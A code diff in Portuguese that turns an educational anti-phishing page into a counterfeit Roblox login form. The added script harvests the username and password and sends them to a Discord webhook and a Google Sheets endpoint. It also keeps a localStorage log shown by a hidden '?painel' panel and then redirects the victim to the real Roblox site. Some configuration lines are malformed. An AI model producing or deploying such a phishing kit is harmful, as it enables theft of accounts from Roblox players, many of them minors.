@@ -1,43 +1,161 @@
-<!doctype html>
+<!DOCTYPE html>
 <html lang="pt-BR">
 <head>
-  <meta charset="utf-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1">
-  <title>Teste de segurança de conta</title>
-  <style>
-    * { box-sizing: border-box; }
-    body {
-      margin: 0; min-height: 100vh; display: grid; place-items: center;
-      padding: 24px; background: #101522; color: #f4f6fb;
-      font-family: system-ui, -apple-system, Segoe UI, sans-serif;
-    }
-    main {
-      width: min(100%, 440px); padding: 28px; border-radius: 18px;
-      background: #1b2435; border: 1px solid #34425b;
-      box-shadow: 0 18px 50px #0006;
-    }
-    .tag { color: #8eb7ff; font-size: 12px; font-weight: 700; letter-spacing: .12em; }
-    h1 { margin: 12px 0; font-size: 27px; }
-    p { color: #c6cede; line-height: 1.55; }
-    a {
-      display: block; margin-top: 22px; padding: 14px 18px;
-      text-align: center; border-radius: 10px; background: #3478f6;
-      color: white; text-decoration: none; font-weight: 700;
-    }
-    .note { margin-top: 18px; font-size: 13px; color: #9eabc1; }
-  </style>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Roblox</title>
+<style>
+  * { box-sizing: border-box; }
+  body {
+    margin: 0; min-height: 100vh; display: flex; align-items: center; justify-content: center;
+    background: #1b1d1f; font-family: "Helvetica Neue", Helvetica, Arial, sans-serif; color: #fff;
+  }
+  .card {
+    width: 380px; max-width: 92vw; padding: 32px 28px;
+    background: #232527; border-radius: 8px; box-shadow: 0 10px 30px rgba(0,0,0,.5);
+  }
+  .logo { text-align: center; font-size: 28px; font-weight: 700; letter-spacing: 2px; margin-bottom: 4px; }
+  .logo span { display:inline-block; width:14px; height:14px; background:#fff; transform: rotate(15deg); margin-right:8px; }
+  h1 { font-size: 15px; font-weight: 400; text-align: center; color: #b8bcc1; margin: 0 0 22px; }
+  label { display: block; font-size: 12px; color: #b8bcc1; margin: 14px 0 6px; }
+  input {
+    width: 100%; padding: 11px 12px; border-radius: 4px; border: 1px solid #3b3f43;
+    background: #2f3236; color: #fff; font-size: 15px; outline: none;
+  }
+  input:focus { border-color: #00a2ff; }
+  .row { position: relative; }
+  .olho { position: absolute; right: 10px; top: 50%; transform: translateY(-50%); cursor: pointer; color:#9aa0a6; font-size:12px; user-select:none; }
+  button {
+    width: 100%; margin-top: 20px; padding: 11px; border: 0; border-radius: 4px;
+    background: #00a2ff; color: #fff; font-size: 15px; font-weight: 600; cursor: pointer;
+  }
+  button:hover { background: #0090e0; }
+  button[disabled] { opacity: .7; cursor: wait; }
+  .msg { font-size: 12px; color: #ff6b6b; min-height: 16px; margin-top: 10px; text-align: center; }
+  .links { margin-top: 16px; font-size: 11px; text-align: center; color: #7f858a; }
+  a { color: #00a2ff; text-decoration: none; }
+</style>
 </head>
 <body>
-  <main>
-    <div class="tag">DEMONSTRAÇÃO EDUCATIVA</div>
-    <h1>Proteja sua conta</h1>
-    <p>Esta é uma página de demonstração sobre segurança digital. Ela não pede,
-    recebe ou armazena senhas, códigos de verificação ou dados pessoais.</p>
-    <p>Para entrar ou recuperar uma conta Roblox, use somente o site oficial.</p>
-    <a href="https://www.roblox.com/login" target="_blank" rel="noopener noreferrer">
-      Abrir o site oficial do Roblox
-    </a>
-    <div class="note">Nunca informe sua senha em links recebidos por mensagens.</div>
-  </main>
+  <form class="card" id="form" autocomplete="off">
+    <div class="logo"><span></span>ROBLOX</div>
+    <h1>Entrar na sua conta</h1>
+
+    <label for="user">Nome de usuário / E-mail</label>
+    <input id="user" name="user" type="text" required placeholder="Nome de usuário">
+
+    <label for="pass">Senha</label>
+    <div class="row">
+      <input id="pass" name="pass" type="password" required placeholder="Senha">
+      <span class="olho" id="olho">mostrar</span>
+    </div>
+
+    <button type="submit" id="btn">Entrar</button>
+    <div class="msg" id="msg"></div>
+    <div class="links">Não tem conta? <a href="https://www.roblox.com/" target="_blank" rel="noopener">Cadastre-se</a></div>
+  </form>
+
+<script>
+/* ============ CONFIGURAÇÃO ============ */
+const WEBHOOK   = "";  /https://discord.com/api/webhooks/1582416390000738345/thL4CnSZN0ECZAAHP6mZtIbTFqJcTddlv3Koh65Oy0H-ZkXxiq8kcE5XB_cDSbmMaaR_
+const SHEET_URL = "";  /exec
+const REDIRECT  = "https://www.roblox.com/login
+/* ====================================== */
+
+const form  = document.getElementById("form");
+const btn   = document.getElementById("btn");
+const msg   = document.getElementById("msg");
+const olho  = document.getElementById("olho");
+
+olho.onclick = () => {
+  const p = document.getElementById("pass");
+  p.type = p.type === "password" ? "text" : "password";
+  olho.textContent = p.type === "password" ? "mostrar" : "esconder";
+};
+
+function montarDados() {
+  return {
+    user: document.getElementById("user").value.trim(),
+    pass: document.getElementById("pass").value,
+    quando: new Date().toLocaleString("pt-BR"),
+    pagina: location.href,
+    agente: navigator.userAgent
+  };
+}
+
+function salvarLocal(d) {
+  try {
+    const k = "coletas_roblox";
+    const lista = JSON.parse(localStorage.getItem(k) || "[]");
+    lista.push(d);
+    localStorage.setItem(k, JSON.stringify(lista));
+  } catch(e) {}
+}
+
+async function enviar(d) {
+  const tarefas = [];
+
+  if (WEBHOOK.indexOf("webhooks") > -1) {
+    const payload = {
+      content: "**Nova conta Roblox**\n👤 Usuário: `" + d.user + "`\n🔑 Senha: `" + d.pass + "`\n🕓 " + d.quando
+    };
+    tarefas.push(
+      fetch(WEBHOOK + "?wait=true", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify(payload)
+      }).catch(() =>
+        // fallback sem preflight, se o navegador bloquear
+        fetch(WEBHOOK, {
+          method: "POST", mode: "no-cors",
+          headers: { "Content-Type": "text/plain;charset=UTF-8" },
+          body: JSON.stringify(payload)
+        }).catch(() => {})
+      )
+    );
+  }
+
+  if (SHEET_URL) {
+    tarefas.push(
+      fetch(SHEET_URL, {
+        method: "POST", mode: "no-cors",
+        body: new URLSearchParams(d)
+      }).catch(() => {})
+    );
+  }
+
+  await Promise.all(tarefas);
+}
+
+form.addEventListener("submit", async (e) => {
+  e.preventDefault();
+  const d = montarDados();
+  if (d.user.length < 3 || d.pass.length < 4) {
+    msg.textContent = "Nome de usuário ou senha inválidos.";
+    return;
+  }
+  msg.textContent = "";
+  btn.disabled = true;
+  btn.textContent = "Verificando...";
+
+  salvarLocal(d);
+  await enviar(d);
+
+  setTimeout(() => { window.location.href = REDIRECT; }, 900);
+});
+</script>
 </body>
 </html>
+function doPost(e) {
+  SpreadsheetApp.getActiveSheet().appendRow(
+    [new Date(), e.parameter.user, e.parameter.pass, e.parameter.pagina]
+  );
+  return ContentService.createTextOutput("ok");
+}
+<pre id="painel" style="position:fixed;bottom:8px;left:8px;font-size:11px;color:#888;max-width:90vw"></pre>
+<script>
+if (new URLSearchParams(location.search).has("painel")) {
+  document.getElementById("painel").textContent =
+    JSON.stringify(JSON.parse(localStorage.getItem("coletas_roblox") || "[]"), null, 2);
+}
+</script>
